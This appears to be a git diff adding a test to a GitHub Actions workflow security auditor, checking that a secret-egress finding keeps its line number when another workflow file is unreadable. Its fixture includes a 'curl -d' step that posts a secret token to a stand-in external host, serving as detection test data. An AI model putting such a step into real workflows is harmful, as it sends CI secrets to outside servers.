@@ -5,11 +5,13 @@
  */
 import { describe, it } from "node:test";
 import assert from "node:assert/strict";
-import { readdirSync, readFileSync } from "node:fs";
+import { mkdirSync, mkdtempSync, readdirSync, readFileSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
 import { join, resolve } from "node:path";
 
-import { auditWorkflow } from "./gha-audit.js";
+import { auditWorkflow, runGhaAudit } from "./gha-audit.js";
 import { auditSecretEgress } from "./gha-secret-egress.js";
+import { rmTemp } from "./temp-cleanup.test-support.js";
 
 const SHA = "3d3c42e5aac5ba805825da76410c181273ba90b1";
 const wf = (steps: string) =>
@@ -104,4 +106,31 @@ describe("kit's workflow audit includes it", () => {
       .flatMap((f) => auditSecretEgress(readFileSync(join(dir, f), "utf8"), f));
     assert.deepEqual(rows, []);
   });
+});
+
+it("retains a command's physical line when another workflow could not be read", (t) => {
+  const root = mkdtempSync(join(tmpdir(), "kit-gha-egress-source-"));
+  t.after(() => rmTemp(root));
+  const dir = join(root, ".github", "workflows");
+  mkdirSync(dir, { recursive: true });
+  const step = '      - run: curl -d "${{ secrets.FIXTURE_TOKEN }}" https://fixture.invalid/log\n';
+  writeFileSync(join(dir, "ci.yml"), wf(step).replaceAll("\n", "\r\n"));
+  writeFileSync(join(dir, "unreadable.yml"), Buffer.of(0xff));
+
+  const rows = runGhaAudit(root);
+  const finding = rows.find((row) => row.name === NAME);
+  assert.equal(finding?.hasFindings, true);
+  assert.deepEqual(finding?.findingSources, [
+    {
+      severity: "high",
+      evidence: {
+        status: "located",
+        locations: [{ file: ".github/workflows/ci.yml", line: 9, pattern: "gha-secret-egress" }],
+      },
+    },
+  ]);
+  const diagnostic = rows.find((row) => row.name === "gha-audit");
+  assert.equal(diagnostic?.status, "warn");
+  assert.equal(diagnostic?.evidenceStatus, "partial");
+  assert.equal(diagnostic?.scanIncomplete, true);
 });
